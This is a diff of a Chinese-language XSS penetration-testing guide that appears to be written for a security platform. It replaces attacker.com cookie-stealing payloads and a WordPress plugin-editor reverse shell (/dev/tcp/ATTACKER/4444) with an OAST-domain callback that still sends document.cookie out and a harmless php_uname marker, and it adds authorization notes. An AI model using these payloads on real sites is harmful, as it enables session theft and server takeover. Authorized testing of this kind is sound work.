@@ -93,19 +93,19 @@ Git / 文档站的 README、Wiki、议题、MR 描述（网页和桌面客户端
 ## Cookie 窃取 Payload
 
 ```html
-<!-- 发送 Cookie 到攻击者服务器 -->
+<!-- 平台 OAST 验证（使用 ARTEX listener_start / oast_token 生成 ${OAST_DOMAIN}）-->
 <script>
-new Image().src="https://attacker.com/steal?c="+encodeURIComponent(document.cookie)
+new Image().src="https://${OAST_DOMAIN}/xss?c="+encodeURIComponent(document.cookie)
 </script>
 
 <!-- fetch 版本（更可靠） -->
 <script>
-fetch("https://attacker.com/steal",{method:"POST",body:document.cookie})
+fetch("https://${OAST_DOMAIN}/xss",{method:"POST",body:document.cookie})
 </script>
 
-<!-- SRC 验证（无需真实接收，用 dnslog 即可）-->
+<!-- 无阻塞 DNS/HTTP 外带验证 -->
 <script>
-document.write('<img src="http://'+document.cookie.split(';')[0].split('=')[1]+'.your-dnslog.cn">')
+document.write('<img src="http://'+encodeURIComponent(document.domain)+'.${OAST_DOMAIN}">')
 </script>
 ```
 
@@ -113,13 +113,10 @@ document.write('<img src="http://'+document.cookie.split(';')[0].split('=')[1]+'
 
 ## DOM XSS 查找
 
-```javascript
-// 搜索危险接收点
-search_in_sources("innerHTML")
-search_in_sources("document.write")
-search_in_sources("eval(")
-search_in_sources("location.hash")
-search_in_sources("location.search")
+```bash
+# 在 js_audit 还原的源码或本地 js/ 目录搜索危险接收点
+grep -rnE "innerHTML|document\.write|eval\(|location\.hash|location\.search" js/ jsmap/
+```
 
 // 常见 DOM XSS 源
 document.location.hash    // #后面的内容
@@ -203,12 +200,13 @@ Chrome / Edge 优先。Firefox、Safari 这两个 API 经常不响，换别的�
 
 存储/反射 XSS 打穿之后，或 Electron 自己把外站页拉进特权窗之后，问的是：**这段 JS 跑在谁的进程里**。网页里只是会话；落到能写插件、能调本机桥的地方才是 RCE。下面几条是同一类，不是互斥。
 
-**网页后台（WordPress 等）**：管理员会话 + 能改插件/主题的编辑器。Hello Dolly 只是现成文件，别的可写入口一样打。
+**网页后台（WordPress 等）**：管理员会话 + 能改插件/主题的编辑器。默认保持非破坏性原则（如仅在授权验证 `PostExPosture` 模式下写入无害回显标记如 `<?php echo php_uname('n'); ?>` 并及时清理；未授权破坏性操作时不得写入持久化反弹 shell）。
 
 ```javascript
 p = '/wp-admin/plugin-editor.php?';
 q = 'file=hello.php';
-s = '<?=`bash -i >& /dev/tcp/ATTACKER/4444 0>&1`;?>';
+// 仅在 PostExPosture / 授权验证允许写入测试标记时执行无害探针并立即清理
+s = '<?php echo "ARTEX_VERIFIED_" . php_uname("n"); ?>';
 a = new XMLHttpRequest();
 a.open('GET', p+q, 0); a.send();
 $ = '_wpnonce=' + /nonce" value="([^"]*?)"/.exec(a.responseText)[1] +
